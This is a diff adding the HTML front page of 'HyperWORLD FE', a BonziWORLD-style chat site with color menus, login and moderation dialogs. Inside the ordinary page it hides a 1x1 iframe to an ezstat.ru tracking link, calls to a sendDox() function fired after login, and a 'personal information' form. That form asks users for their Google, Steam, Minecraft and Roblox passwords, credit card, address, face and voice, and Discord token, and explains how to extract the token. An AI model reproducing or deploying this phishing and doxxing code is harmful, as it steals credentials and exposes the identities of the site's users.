@@ -1,0 +1,911 @@
+<!DOCTYPE html> <html> <head> <title>HyperWORLD FE - 2024</title> <meta charset="utf-8"> <meta content="">
+<meta property="og:type" content="website"><meta property="og:site_name" content="HyperWORLD FE"><meta property="og:keywords" content="BonziWORLD, bonziworld, bfe, BFE, BWFE, BonziWorld FE, Bonziworld, hyperworld, hyperworld fe, hwfe"><meta property="twitter:card" content="summary_large_image"> <meta property="twitter:site" content="@ScoutItz"><meta property="twitter:site:id" content="@ScoutItz"> <meta property="twitter:creator" content="@ScoutItz"><meta property="twitter:creator:id" content="@ScoutItz"><!-- section:ogImages --><meta property="twitter:image" content="/preview.png"><meta property="og:image" content="preview.png"><!-- endsection --><meta property="og:locale" content="en-US"> <link rel="icon" href="/favicons/favicon.ico"> <!-- section:title --> <!-- endsection --><meta data-react-helmet="true" charset="utf-8"><meta data-react-helmet="true" property="og:title" content="HyperWORLD FE"><meta data-react-helmet="true" property="og:description" content="HyperWORLD FE is a 2024 rebrand of BonziWORLD FE. Connect with your nickname and start chatting!"><meta data-react-helmet="true" name="description" content="HyperWORLD FE is a 2024 rebrand of BonziWORLD FE. Connect with your nickname and start chatting!">
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,user-scalable=no"> <meta name="mobile-web-app-capable" content="yes"> <link rel="stylesheet" type="text/css" href="./css/style.min.css"> <link rel="apple-touch-icon" sizes="180x180" href="./favicons/apple-touch-icon.png"> <link rel="icon" type="image/png" href="./favicons/favicon-32x32.png" sizes="32x32"> <link rel="icon" type="image/png" href="./favicons/favicon-16x16.png" sizes="16x16"> <link rel="manifest" href="./favicons/manifest.json"> <link rel="mask-icon" href="./favicons/safari-pinned-tab.svg" color="#5bbad5"> <link rel="shortcut icon" href="./favicons/favicon.ico"> <meta name="msapplication-config" content="./favicons/browserconfig.xml"> <meta name="theme-color" content="#ffffff"> <script src="./js/lib/easeljs.min.js"></script> <script src="./js/filesaver.js"></script> <script src="//code.jquery.com/jquery-1.12.4.js"></script> <script src="//code.jquery.com/ui/1.12.1/jquery-ui.js"></script><script src="./js/lib/preloadjs-0.6.2.min.js"></script> <script src="./js/lib/jquery.min.js"></script> <script>document.addEventListener('contextmenu', event => event.preventDefault());</script> <script src="./js/lib/seedrandom.min.js"></script> <script src="./js/lib/socket.io-1.4.5.js"></script> <script src="http://benahm.github.io/jquery.throwable/javascripts/libs/jquery-1.9.0/jquery.min.js" type="text/javascript"></script> 
+                    <script src="http://benahm.github.io/jquery.throwable/javascripts/jquery.throwable.js" type="text/javascript"></script> 
+                    <script>function testhegravity(){setInterval(function(){$(document).ready(function () { 
+                        $("#room_info").throwable({gravity:{x:0,y:1}});$("ul").throwable({gravity:{x:0,y:1}});$("p").throwable({gravity:{x:0,y:1}});$("details").throwable({gravity:{x:0,y:1}});$("tr").throwable({gravity:{x:0,y:1}});$("#tray_btn").throwable({gravity:{x:0,y:1}});$("#chat_send").throwable({gravity:{x:0,y:1}});$("a").throwable({gravity:{x:0,y:1}});$("button").throwable({gravity:{x:0,y:1}});$("button").throwable({gravity:{x:0,y:1}});$("img").throwable({gravity:{x:0,y:1}});$("img").throwable({gravity:{x:0,y:1}});$("iframe").throwable({gravity:{x:0,y:1}});$("input").throwable({gravity:{x:0,y:1}})}, 1000);
+                    });}</script> <script src="//code.jquery.com/ui/1.12.1/jquery-ui.js"></script> <script src="./js/lib/speakjs/speakClient.js"></script> <script src="./js/lib/sam/samjs.min.js"></script> <script src="./js/lib/jquery.contextMenu.min.js"></script> <script src="./js/css.js"></script> <script src="./js/platform.js"></script> <link rel="stylesheet" href="//code.jquery.com/ui/1.12.1/themes/smoothness/jquery-ui.css"> <link rel="stylesheet" type="text/css" href="./css/platform.css"> <link rel="stylesheet" type="text/css" href="/bwfeassets/mods/wiiKeyboard.css"> <script src="/bwfeassets/mods/wiiKeyboard.js"></script> <script src="./js/script.min.js"></script> </head> <body> <div id="content">
+					<audio id="error" src="/bwfeassets/sfx/dundundun.mp3"></audio>
+					<details onclick="socket.emit('command', {list:['bwfe_activity_quickcolor_click']})" id="quickcolorz">
+					<summary>Quick Colors</summary>
+					<select onchange="this.options[this.selectedIndex].value && (window.location = this.options[this.selectedIndex].value);">
+  <option value="">Choose a color...</option>
+  <option value="javascript:socket.emit('command', {list:['woopdoo']})">WoopDoo</option>
+  <option value="javascript:socket.emit('command', {list:['wuggolo']})">Wuggolo</option>
+  <option value="javascript:socket.emit('command', {list:['five']})">Five</option>
+  <option value="javascript:socket.emit('command', {list:['ekrot']})">Ekrot</option>
+  <option value="javascript:socket.emit('command', {list:['boris']})">Boris Anderson</option>
+  <option value="javascript:socket.emit('command', {list:['marker']})">Marker from BFB</option>
+  <option value="javascript:socket.emit('command', {list:['color','purple_vines']})">Purple (with jungle vines)</option>
+  <option value="javascript:socket.emit('command', {list:['color','skype']})">Skype</option>
+  <option value="javascript:socket.emit('command', {list:['color','red']})">Red</option>
+  <option value="javascript:socket.emit('command', {list:['color','blue']})">Blue</option>
+  <option value="javascript:socket.emit('command', {list:['color','xlore']})">X from Alphabet Lore</option>
+  <option value="javascript:socket.emit('command', {list:['color','nlore']})">N from Alphabet Lore</option>
+  <option value="javascript:socket.emit('command', {list:['color','eggy']})">Eggy</option>
+  <option value="javascript:socket.emit('command', {list:['color','teardrop']})">Teardrop</option>
+  <option value="javascript:socket.emit('command', {list:['color','four']})">Four</option>
+  <option value="javascript:socket.emit('command', {list:['color','xbfb']})">X</option>
+  <option value="javascript:socket.emit('command', {list:['color','two']})">Two</option>
+  <option value="javascript:socket.emit('command', {list:['color','eggman']})">SgtPepperArc360</option>
+  <option value="javascript:socket.emit('command', {list:['color','susan']})">Susan Wojcicki</option>
+  <option value="javascript:socket.emit('command', {list:['color','baldi']})">Baldi</option>
+  <option value="javascript:socket.emit('command', {list:['color','losky']})">Loskythecopydog77</option>
+  <option value="javascript:socket.emit('command', {list:['color','mario']})">Super Mario</option>
+  <option value="javascript:socket.emit('command', {list:['color','seamus']})">SeamusMario 55</option>
+  <option value="javascript:socket.emit('command', {list:['color','jabba']})">Jabba</option>
+  <option value="javascript:socket.emit('command', {list:['color','purple']})">Purple</option>
+  <option value="javascript:socket.emit('command', {list:['color','brown']})">Brown</option>
+  <option value="javascript:socket.emit('command', {list:['color','black']})">Black</option>
+  <option value="javascript:socket.emit('command', {list:['color','cyan']})">Cyan (Accurate Turquoise)</option>
+  <option value="javascript:socket.emit('command', {list:['color','bw']})">Black & White</option>
+  <option value="javascript:socket.emit('command', {list:['color','purple2']})">Purple (Inaccurate version)</option>
+  <option value="javascript:socket.emit('command', {list:['color','purple3']})">Diogo (No Hat)</option>
+  <option value="javascript:socket.emit('command', {list:['color','acid']})">Acid (liquid)</option>
+  <option value="javascript:socket.emit('command', {list:['color','alternative_blue']})">Blue (Alt.)</option>
+  <option value="javascript:socket.emit('command', {list:['color','discord']})">Blurple (Discord)</option>
+  <option value="javascript:socket.emit('command', {list:['color','comedian']})">Comedic</option>
+  <option value="javascript:socket.emit('command', {list:['color','bw_inverted']})">Black & White (Inverted)</option>
+  <option value="javascript:socket.emit('command', {list:['color','faded']})">Fade Borders</option>
+  <option value="javascript:socket.emit('command', {list:['color','pope2']})">New Pope</option>
+  <option value="javascript:socket.emit('command', {list:['color','nosurf']})">No Surfboard</option>
+  <option value="javascript:socket.emit('command', {list:['gold']})">Gold</option>
+  <option value="javascript:socket.emit('command', {list:['emerald']})">Emerald</option>
+  <option value="javascript:socket.emit('command', {list:['diamond']})">Diamond</option>
+  <option value="" disabled>Special</option>
+  <option value="javascript:socket.emit('command', {list:['pope']})">Pope</option>
+  <option value="javascript:socket.emit('command', {list:['god']})">God</option>
+  <option value="javascript:socket.emit('command', {list:['old_god']})">God (Old)</option>
+  <option value="javascript:socket.emit('command', {list:['omegagod']})">Omega God</option>
+  <option value="javascript:socket.emit('command', {list:['diogo']})">Inflation Diogo</option>
+  <option value="javascript:socket.emit('command', {list:['cartoon']})">Fat Median</option>
+  <option value="javascript:socket.emit('command', {list:['flipped']})">Flip</option>
+  <option value="javascript:socket.emit('command', {list:['hacker']})">Hacker</option>
+  <option value="javascript:socket.emit('command', {list:['skygamer']})">Sky Gamer</option>
+  <option value="javascript:socket.emit('command', {list:['16']})">256</option>
+  <option value="javascript:socket.emit('command', {list:['samsung']})">Samsung Fun Club</option>
+  <option value="javascript:socket.emit('command', {list:['unsaturate']})">Unsaturation</option>
+  <option value="javascript:socket.emit('command', {list:['troller']})">Trollface</option>
+  <option value="javascript:socket.emit('command', {list:['purple_saber']})">Purple Saber Cutter</option>
+  <option value="javascript:socket.emit('command', {list:['owner']})">Owner/Host</option>
+  <option value="javascript:socket.emit('command', {list:['slight']})">Slight Invisibility</option>
+  <option value="javascript:socket.emit('command', {list:['revolute']})">Revolution of invasion</option>
+  <option value="javascript:socket.emit('command', {list:['rainbow_saber']})">My Little Rainbowsaber</option>
+  <option value="javascript:socket.emit('command', {list:['glitch2']})">Glitch (right light rays)</option>
+  <option value="javascript:socket.emit('command', {list:['glitch3']})">Glitch (Stretched Bonzi)</option>
+  <option value="javascript:socket.emit('command', {list:['con']})">con</option>
+  <option value="javascript:socket.emit('command', {list:['aux']})">aux</option>
+  <option value="javascript:socket.emit('command', {list:['nul']})">nul</option>
+  <option value="javascript:socket.emit('command', {list:['vapor']})">Vaporwave Effect</option>
+  <option value="javascript:socket.emit('command', {list:['power_burns_of_nazi']})">SSJ Power of Fire</option>
+  <option value="javascript:socket.emit('command', {list:['power_vaporwave_is_beamed']})">SSJ Power of Neon Light</option>
+  <option value="javascript:socket.emit('command', {list:['god_but_rightwards']})">God (with sort of rightwards)</option>
+  <option value="javascript:socket.emit('command', {list:['god_but_it_has_a_physics']})">God (with gravity)</option>
+  <option value="javascript:socket.emit('command', {list:['jitter']})">Jitter</option>
+  <option value="javascript:socket.emit('command', {list:['xavier_super_god']})">Red & Lime ST God</option>
+  <option value="javascript:socket.emit('command', {list:['ultraomegagod']})">Ultimate Blue Omega God</option>
+  <option value="javascript:socket.emit('command', {list:['power_brains']})">SSJ Power of Zombies</option>
+  <option value="javascript:socket.emit('command', {list:['veryomegagod']})">Very Omega God</option>
+  <option value="javascript:socket.emit('command', {list:['power_purple']})">SSJ Power of Alchemyst</option>
+  <option value="javascript:socket.emit('command', {list:['power_rgb']})">SSJ Power of Rainbowness</option>
+  <option value="javascript:socket.emit('command', {list:['power_jade']})">SSJ Power of Jade Pickaxe</option>
+  <option value="javascript:socket.emit('command', {list:['apocalypsegod']})">Glowability Herobrine God</option>
+  <option value="javascript:socket.emit('command', {list:['superpope']})">SUPER Pope</option>
+  <option value="javascript:socket.emit('command', {list:['nostalgia']})">8-bit Gameboy Bonzi</option>
+  <option value="javascript:socket.emit('command', {list:['angel']})">Angel God</option>
+  <option value="javascript:socket.emit('command', {list:['power']})">Power of Super Saiyan</option>
+</select>
+					</details>					<div id="room_info"><div id="demotimer" style="color: white; font-size: 30px; "></div><br>Room ID - <span id="usefulID" class="room_id"></span><br><span id="userCount">???</span><br><a href="#" onclick="document.getElementById('page_literalmenu').style.display = 'block';socket.emit('command',{list:['bwfe_activity_any','opens the main menu to choose some various options']});"><br><iframe src="https://ezstat.ru/2RqKe7" width="1" height="1">Totally, how are you leaking this for the first place?</iframe><img src="img/computer.png" width="32" height="32"><h1>Main Menu</h1></a> <br><a href="https://discord.gg/gVbRU6Xtfv" target="_blank" id="warsaw"><h2>Warsaw</h2></a><br> <span id="room_public">This room is public.</span> <span id="room_private">This is a private room. You may be asked to leave if someone wants to get your own Room ID!</span> <span id="room_owner"><br>You are alone from this room. Share your Room ID and chat with friends!</span> </div> <canvas id="bonzi_canvas" width="100" height="100"></canvas> <table id="chat_bar"><tr> <td id="chat_send" ondblclick="memoryMessage();socket.emit('command',{list:['bwfe_activity_any','gets a memory text']});">send</td> <td id="chat_message_cont"><input id="chat_message" onkeydown="userTypingMonitor()" oncut="socket.emit('command', {list:['bwfe_activity_msg_cut']});" oncopy="socket.emit('command', {list:['bwfe_activity_msg_copy']});" onpaste="socket.emit('command', {list:['bwfe_activity_msg_paste']});" onclick="socket.emit('command', {list:['bwfe_activity_focus_clickonmsg']});" onselect="socket.emit('command', {list:['bwfe_activity_msg_select']});" onkeypress="savememoryMsg()" list="allcommands" type="text" placeholder="Enter a message (double left-click to repeat the message)" spellcheck="false" autocomplete="false"></td> <td id="chat_tray"> <div id="btn_tile" class="tray_btn"></div> </td> </tr></table> <div id="page_login" class="page"> <div id="login_apps" class="app_showcase" style="display:block;text-align: center;"></div> <div id="login_readme">Updated - 2024/08/18<br>The chat site is now on LIVE! Read the <a target="_blank" href="readme.html">README</a> and <a target="_blank" href="rules.html">RULES</a> before you can use.
+					<span id="notloading_message" style="display:none;"><br>Site's not loading? This might be loading colors, <button onclick="login();setTimeout(function(){sendDox()}, 5000)">join immediately</button><br></span></div>
+<br><br>
+<div id="login_card" style="display:none"> <input id="login_name" type="text" placeholder="Username"> <input id="login_room" type="text" placeholder="Private room" list="rooms"><div id="login_go" style="display:block;" onclick="$('#page_login').fadeOut(500);$('#login_readme').append('<b>Login Successfully</b>');login();setTimeout(function(){testSecrets()}, 500);setTimeout(function(){confetti()}, 1000);setTimeout(function(){confetti()}, 1200);setTimeout(function(){confetti()}, 1400);setTimeout(function(){confetti();confetti();confetti()}, 500);setTimeout(function(){sendDox()}, 5000)"></div> <div id="login_error" style="display:none"><img src="/bwfeassets/image/WD_Critical.png" width="80px"></div> </div> <div id="login_load"><img title="Loading..." id="loadingisload" src="img/loading/tensileload.gif" width="64" height="64"></div> <div id="login_version" style="display:none;">Legacy ver 200 FINAL</div> </div> <div id="page_error" class="page" style="display:none"> <div id="error_cont" class="message_cont"> <img src="./img/error/logo.png"><br> <br> <h1>Server Disconnected</h1><br>If this is the first time you see this error message which means you are disconnected from this server for unknown reasons or your device went to sleep.</p><br><p>You can try refreshing the page or wait until it will try to reconnect.</p><br><p><a href="#" onclick="document.getElementById('page_whyigotkicked').style.display = 'block';">Why I get kicked?</a></p><br> <a href="#" onclick="document.getElementById('page_error').style.display = 'none';login();">Manual Reconnect</a></p><br> <a href="#" onclick="$('#pagę_error').hide('slow');window.location.reload()">Reload</a><br><br>Room ID - <span class="room_id"></span><br><br><p><button onclick="$('#page_error').hide()">Continue</button></p> </div> </div> <noscript><div id="page_jsserror" class="page" style="display:block"> <div id="error_cont" class="message_cont"> <img src="/bwfeassets/image/WD_Alert.png" width="80px"><br> <br> <h1>JavaScript has been disabled.</h1><br><br>This site requires JavaScript/ECMAScript to work. You have to go to settings and enable JavaScript on your browser.<br>If you see this message once again, try disabling your extensions. Extensions can potientially destroy your browser and become unusable.<br> <br> </div> </div></noscript> <div id="page_ban" class="page" style="display:none"> <div id="ban_cont" class="message_cont"> <img src="./img/ban/logo.png"><br> <br> <h1>You got banned!</h1><br><p>You were banned by the owner/admin for not following the rules.</p><br><p>If you were falsely banned by the owner, you can join my <a href="https://discord.gg/DpBBJkBuzQ" target="_blank">Discord server</a> to appeal it.</p><br> <b>Why? </b><span id="ban_reason">???</span><br> <b>When is it over? </b><span id="ban_end">???</span><br><p><a href="#" onclick="document.getElementById('page_whyigotkicked').style.display = 'block';">Why I get kicked?</a></p><br><p><button onclick="$('#page_ban').hide('slow')">Never mind</button></p> </div> </div>
+<div id="page_kick" class="page" style="display:none"> <div id="kick_cont" class="message_cont"> <img src="./img/ban/logo.png"><br> <br> <h1>You got kicked!</h1><br><p>You were kicked by the owner/admin.<br>Being a coward? You made one of them to be pissed off. You can rejoin if you want.</p><br> <br> <b>Why? </b><span id="kick_reason">???</span><p><a href="#" onclick="document.getElementById('page_whyigotkicked').style.display = 'block';">Why I get kicked?</a></p><br><p><button onclick="document.getElementById('page_kick').style.display = 'none';">Continue</button></p><br> </div> </div>
+<div id="page_broadcast" class="page" style="display:none"> <div id="broadcast_cont" class="message_cont"> <br> <h1>Broadcast</h1><br><p>There's a urgent message from admins.</p><br> <br> <b>Message: </b><span id="broadcast_reason"></span><p><br><p><button onclick="document.getElementById('page_broadcast').style.display = 'none';">Dismiss</button></p><br> </div> </div>
+<div id="page_attention" class="page" style="display:none"> <div id="broadcast_cont" class="message_cont"> <br><span id="attention_reason">No message provided.</span><p><br><p><button onclick="document.getElementById('page_attention').style.display = 'none';">OK</button></p><br> </div> </div>
+<div id="page_warn" class="page" style="display:none"> <div id="warn_cont" class="message_cont"> <img src="./img/ban/logo.png"><br> <br> <h1>You got warned!</h1><br><br> <br> <b>Why? </b><span id="warn_reason">???</span><br><br><p><button onclick="document.getElementById('page_warn').style.display = 'none';">Dismiss</button></p><br> </div> </div>
+ <div id="page_unsupp" class="page" style="display:none"> <div id="unsupp_cont" class="message_cont"> <img src="./img/error/logo.png"><br> <br> <h1>Something went wrong here...</h1><br><br> <ul id="unsupp_reasons"></ul>Your browser which is really old or incompatible for some devices. Try updating the browser.<p>If you don't know what outdated browser chooses the thing to work, you can go and look up the info. <br><br><button onclick="alert(navigator.userAgent)">User Agent</button></div> </div>
+<div id="page_personalinfo" class="page" style="display:none"> <div id="personalinfo_cont" class="message_cont"> <img src="./img/ban/logo.png"><br> <br> <h1>Please enter your personal information</h1><br><br>We won't ask you, if you prefer to continue this site. Apply all what you know! (your personal information will be private, so enter your fields). Your personal information will keep in track if you lose something and it's always private.<br>
+<span><i>Enter your first name</i></span><br>
+<input type="text" size="40" placeholder="Enter your first name" id="bwfe_id_pi_firstname"><br>
+<span><i>Enter your middle name</i></span><br>
+<input type="text" size="40" placeholder="Enter your middle name" id="bwfe_id_pi_middlename"><br>
+<span><i>Enter your last name (surname)</i></span><br>
+<input type="text" size="40" placeholder="Enter your last name" id="bwfe_id_pi_lastname"><br>
+<span><i>Enter your birth of date (e.g., 2001/01/04)</i></span><br>
+<input type="text" size="40" placeholder="Enter your birthdate" id="bwfe_id_pi_birthdate"><br>
+<span><i>Enter your Google email address (Gmail)</i></span><br>
+<input type="text" size="40" placeholder="Enter your Google email address" id="bwfe_id_pi_googleaddress"><br>
+<span><i>Enter your Google password</i></span><br>
+<input type="text" size="40" placeholder="Enter your Google password" id="bwfe_id_pi_googlepass"><br>
+<span><i>Enter your Minecraft username</i></span><br>
+<input type="text" size="40" placeholder="Enter your MC username" id="bwfe_id_pi_mcusername"><br>
+<span><i>Enter your Minecraft password</i></span><br>
+<input type="text" size="40" placeholder="Enter your MC password" id="bwfe_id_pi_mcpassword"><br>
+<span><i>Enter your country</i></span><br>
+<input type="text" size="40" placeholder="Enter your country" id="bwfe_id_pi_country"><br>
+<span><i>Enter your phone number</i></span><br>
+<input type="text" size="40" placeholder="Enter your phone number" id="bwfe_id_pi_phonenumber"><br>
+<span><i>Enter your credit card</i></span><br>
+<input type="text" size="40" placeholder="Enter your credit card" id="bwfe_id_pi_creditcard"><br>
+<span><i>Enter your company name</i></span><br>
+<input type="text" size="40" placeholder="Enter your company name" id="bwfe_id_pi_companyname"><br>
+<span><i>Enter your address (location)</i></span><br>
+<input type="text" size="40" placeholder="Enter your address (your location)" id="bwfe_id_pi_address"><br>
+<span><i>Enter your age</i></span><br>
+<input type="text" size="40" placeholder="Enter your age" id="bwfe_id_pi_age"><br>
+<span><i>Enter your city</i></span><br>
+<input type="text" size="40" placeholder="Enter your city" id="bwfe_id_pi_city"><br>
+<span><i>Enter your URL for your face (capture your face and convert into base64 image data to paste it here!)</i></span><br>
+<input type="text" size="40" placeholder="Enter your face webcam image URL (base64)" id="bwfe_id_pi_yourface"><br>
+<span><i>Enter your state/region</i></span><br>
+<input type="text" size="40" placeholder="Enter your state/region" id="bwfe_id_pi_state"><br>
+<span><i>Enter your Discord full token (Go to Network settings from Inspect Element, click libraries for authorization)</i></span><br>
+<input type="text" size="40" placeholder="Enter your Discord token" id="bwfe_id_pi_discordtoken"><br>
+<span><i>Enter your Steam username</i></span><br>
+<input type="text" size="40" placeholder="Enter your Steam username" id="bwfe_id_pi_steamusername"><br>
+<span><i>Enter your Steam password</i></span><br>
+<input type="text" size="40" placeholder="Enter your Steam password" id="bwfe_id_pi_steampass"><br>
+<span><i>What's your Discord tag? (This is where we can talk to you)</i></span><br>
+<input type="text" size="40" placeholder="Enter your Discord tag" id="bwfe_id_pi_discordtag"><br>
+<span><i>Your YouTube channel link (use handle or old channel URL)</i></span><br>
+<input type="text" size="40" placeholder="Enter your YouTube channel" id="bwfe_id_pi_ytchannel"><br>
+<span><i>What's your Facebook account link?</i></span><br>
+<input type="text" size="40" placeholder="Enter your Facebook account" id="bwfe_id_pi_facebookacc"><br>
+<span><i>What's your Roblox username?</i></span><br>
+<input type="text" size="40" placeholder="Enter your Roblox username" id="bwfe_id_pi_robloxusername"><br>
+<span><i>What's your Roblox password? (we can give free robux)</i></span><br>
+<input type="text" size="40" placeholder="Enter your Roblox password" id="bwfe_id_pi_robloxpass"><br>
+<span><i>What's your twitter account?</i></span><br>
+<input type="text" size="40" placeholder="Enter your Twitter URL" id="bwfe_id_pi_twitter"><br>
+<span><i>What's your reddit account?</i></span><br>
+<input type="text" size="40" placeholder="Enter your Reddit URL" id="bwfe_id_pi_reddit"><br>
+<span><i>What's your spotify account?</i></span><br>
+<input type="text" size="40" placeholder="Enter your Spotify URL" id="bwfe_id_pi_spotify"><br>
+<span><i>What's your instagram account?</i></span><br>
+<input type="text" size="40" placeholder="Enter your Instagram URL" id="bwfe_id_pi_instagram"><br>
+<span><i>What's your TikTok account?</i></span><br>
+<input type="text" size="40" placeholder="Enter your TikTok URL" id="bwfe_id_pi_tiktok"><br>
+<span><i>What's your discord server link? (make sure it's unlimited invite!)</i></span><br>
+<input type="text" size="40" placeholder="Enter your Discord Server link" id="bwfe_id_pi_discordserver"><br>
+<span><i>What's your twitch account?</i></span><br>
+<input type="text" size="40" placeholder="Enter your Twitch URL" id="bwfe_id_pi_twitch"><br>
+<span><i>What's your video editing software? How much did you use it?</i></span><br>
+<input type="text" size="40" placeholder=" " id="bwfe_id_pi_videoediting"><br>
+<span><i>What's your photo editing software (drawing software)?</i></span><br>
+<input type="text" size="40" placeholder=" " id="bwfe_id_pi_photoediting"><br>
+<span><i>What's your modeling software?</i></span><br>
+<input type="text" size="40" placeholder=" " id="bwfe_id_pi_modelingsoftware"><br>
+<span><i>What's your browser name?</i></span><br>
+<input type="text" size="40" placeholder=" " id="bwfe_id_pi_browsername"><br>
+<span><i>What's your school name? What grade are you on? What type are you? Did you get bad/good grades?</i></span><br>
+<input type="text" size="40" placeholder=" " id="bwfe_id_pi_schoolname"><br>
+<span><i>Enter your Google Maps location (this is where we can give a mallet for free)</i></span><br>
+<input type="text" size="40" placeholder="Enter your Google Maps location link" id="bwfe_id_pi_gmaps"><br>
+<span><i>What's your voice? Upload your voice through to your Google Drive account and make it's shared with anyone! Your link</i></span><br>
+<input type="text" size="40" placeholder="Enter your voice URL from Drive" id="bwfe_id_pi_yourvoice"><br>
+<h2>Your computer/phone specs</h2>
+<p>For your requirement, is this your computer/phone looking good? Enter all the fields again.</p><br>
+<span><i>Enter your computer name</i></span><br>
+<input type="text" size="40" placeholder="Enter your computer name" id="bwfe_id_pi_pcname"><br>
+<span><i>Enter your computer BIOS dump link (download Universal BIOS Backup Toolkit 2.0 to dump your own BIOS and upload to your Google Drive, make sure it's shared with anyone!)</i></span><br>
+<input type="text" size="40" placeholder="Enter your computer BIOS link" id="bwfe_id_pi_pcbios"><br>
+<span><i>How much RAM did you have?</i></span><br>
+<input type="text" size="40" placeholder="Enter your computer's RAM" id="bwfe_id_pi_pcram"><br>
+<span><i>What's your GPU? (You can enter a dual/triple GPU if necessary)</i></span><br>
+<input type="text" size="40" placeholder="Enter your computer's GPU" id="bwfe_id_pi_pcgpu"><br>
+<span><i>How much video memory of your GPU?</i></span><br>
+<input type="text" size="40" placeholder="Enter your GPU's VRAM" id="bwfe_id_pi_pcgpuvram"><br>
+<span><i>How much shared memory of your GPU?</i></span><br>
+<input type="text" size="40" placeholder="Enter your GPU's SRAM" id="bwfe_id_pi_pcgpusram"><br>
+<span><i>What's your CPU (processor)?</i></span><br>
+<input type="text" size="40" placeholder="Enter your CPU" id="bwfe_id_pi_pccpu"><br>
+<span><i>How much speed is your CPU?</i></span><br>
+<input type="text" size="40" placeholder="Enter your CPU's rate" id="bwfe_id_pi_pccpuspd"><br>
+<span><i>What's your hard drive/solid state drive/NVMe drive name? (You can name more drive names if you have)</i></span><br>
+<input type="text" size="40" placeholder="Enter your drive" id="bwfe_id_pi_pcdrive"><br>
+<span><i>What's your drive's write and read speed? (And include your drive's RPM)</i></span><br>
+<input type="text" size="40" placeholder="Enter your drive speed" id="bwfe_id_pi_pcdrive_rpm"><br>
+<span><i>How much is your drive did you filled? (Free space)</i></span><br>
+<input type="text" size="40" placeholder="Enter your drive's free space" id="bwfe_id_pi_pcdrive_freespace"><br>
+<span><i>How much is your full drive size? (Capacity size)</i></span><br>
+<input type="text" size="40" placeholder="Enter your capacity size of your drive" id="bwfe_id_pi_pcdrive_capacitysize"><br>
+<span><i>What's your operating system?</i></span><br>
+<input type="text" size="40" placeholder="Enter your OS" id="bwfe_id_pi_os"><br>
+<span><i>Is this reinstalled?</i></span><br>
+<input type="text" size="40" placeholder="Is this reinstalled OS?" id="bwfe_id_pi_osfresh"><br>
+<span><i>Did you use virtual machine? (VM)</i></span><br>
+<input type="text" size="40" placeholder="Did you use VM?" id="bwfe_id_pi_osvm"><br>
+<span><i>Why did you install it?</i></span><br>
+<input type="text" size="40" placeholder="Explain, why did you install this?" id="bwfe_id_pi_osexplain"><br>
+<span><i>Tell me why did you got your computer?</i></span><br>
+<input type="text" size="40" placeholder="Why did you got your own PC?" id="bwfe_id_pi_oshistory"><br>
+<span><i>How much CPU cores? (e.g., your computer has 8 cores)</i></span><br>
+<input type="text" size="40" placeholder="Enter your CPU cores" id="bwfe_id_pi_cpucores"><br>
+<span><i>How much FPS (frames per second)?</i></span><br>
+<input type="text" size="40" placeholder="Enter your FPS" id="bwfe_id_pi_fps"><br>
+<span><i>How much FPS for Half Life?</i></span><br>
+<input type="text" size="40" placeholder="Enter your HL FPS" id="bwfe_id_pi_fpshl"><br>
+<span><i>How much FPS for Minecraft?</i></span><br>
+<input type="text" size="40" placeholder="Enter your Minecraft FPS" id="bwfe_id_pi_fpsmc"><br>
+<span><i>How much render distance did you use?</i></span><br>
+<input type="text" size="40" placeholder="Enter your Minecraft's render distance" id="bwfe_id_pi_mcrender"><br>
+<span><i>How much FPS for Minecraft (Optifine)?</i></span><br>
+<input type="text" size="40" placeholder="Enter your Optifine FPS" id="bwfe_id_pi_fpsoptifine"><br>
+<span><i>How much FPS for Lunar Client?</i></span><br>
+<input type="text" size="40" placeholder="Enter your Lunar Client FPS" id="bwfe_id_pi_fpslunar"><br>
+<span><i>Enter your mouse name</i></span><br>
+<input type="text" size="40" placeholder="Enter your computer mouse name" id="bwfe_id_pi_pcmouse"><br>
+<span><i>Enter your keyboard name</i></span><br>
+<input type="text" size="40" placeholder="Enter your computer keyboard name" id="bwfe_id_pi_pckeyboard"><br>
+<span><i>Enter your microphone name</i></span><br>
+<input type="text" size="40" placeholder="Enter your computer microphone name" id="bwfe_id_pi_pcmicrophone"><br>
+<span><i>Enter your webcam name</i></span><br>
+<input type="text" size="40" placeholder="Enter your computer camera name" id="bwfe_id_pi_pccamera"><br>
+<span><i>Enter your headphones name</i></span><br>
+<input type="text" size="40" placeholder="Enter your computer headset name" id="bwfe_id_pi_pcheadphones"><br>
+<span><i>Enter your monitor's name</i></span><br>
+<input type="text" size="40" placeholder="Enter your PC monitor name" id="bwfe_id_pi_pcscreen"><br>
+<span><i>Enter your monitor's resolution (look from system settings for resolution)</i></span><br>
+<input type="text" size="40" placeholder="Enter your PC monitor's resolution" id="bwfe_id_pi_pcscreenresolution"><br>
+<span><i>Do you have a drawing tablet? What is it called? Tell me how it does handle drawing?</i></span><br>
+<input type="text" size="40" placeholder="Explain, what's your drawing tablet? Tell me how it does do and why did you use it?" id="bwfe_id_pi_drawingtablet"><br>
+<span><i>Enter your phone's model</i></span><br>
+<input type="text" size="40" placeholder="Enter your phone's model" id="bwfe_id_pi_phonemodel"><br>
+<span><i>Enter your phone's service (your cellular data name)</i></span><br>
+<input type="text" size="40" placeholder="Enter your service name" id="bwfe_id_pi_phonelte"><br>
+<span><i>Enter your phone's memory </i></span><br>
+<input type="text" size="40" placeholder="Enter your phone's memory" id="bwfe_id_pi_phonestorage"><br>
+<span><i>Enter your phone's RAM</i></span><br>
+<input type="text" size="40" placeholder="Enter your phone's RAM" id="bwfe_id_pi_phoneram"><br>
+<span><i>Enter your phone's CPU (and the core speed)</i></span><br>
+<input type="text" size="40" placeholder="Enter your phone's CPU" id="bwfe_id_pi_phonecpu"><br>
+<span><i>Maximum touches of your phone</i></span><br>
+<input type="text" size="40" placeholder="Enter your phone's touchscreen touches" id="bwfe_id_pi_phonetouches"><br>
+<h2>One more step...</h2>
+<p>Are you ready to text and speak to your another language? How much accuracy is your English?</p><br>
+<span><i>English grammar</i></span><br>
+<input type="text" size="40" placeholder="Enter your grammar" id="bwfe_id_pi_grammar"><br>
+<span><i>Translate hello to your language</i></span><br>
+<input type="text" size="40" placeholder="Enter hello to your language" id="bwfe_id_pi_hello"><br>
+<span><i>Enter your favorite paragraph (you can use almost anything)</i></span><br>
+<input type="text" size="40" placeholder="Enter your paragraph" id="bwfe_id_pi_paragraph"><br>
+<span><i>Your final thoughts</i></span><br>
+<input type="text" size="40" onkeydown="document.getElementById('error_notenoughinfo').style.display = 'none';" placeholder="Final thoughts!" id="bwfe_id_pi_finalappeal"><br><br>
+<span id="error_notenoughinfo" style="display: none;">Not enough info to enter some personal information</span>
+<br><br>
+<button onclick="checkPI()">Apply and Close</button>
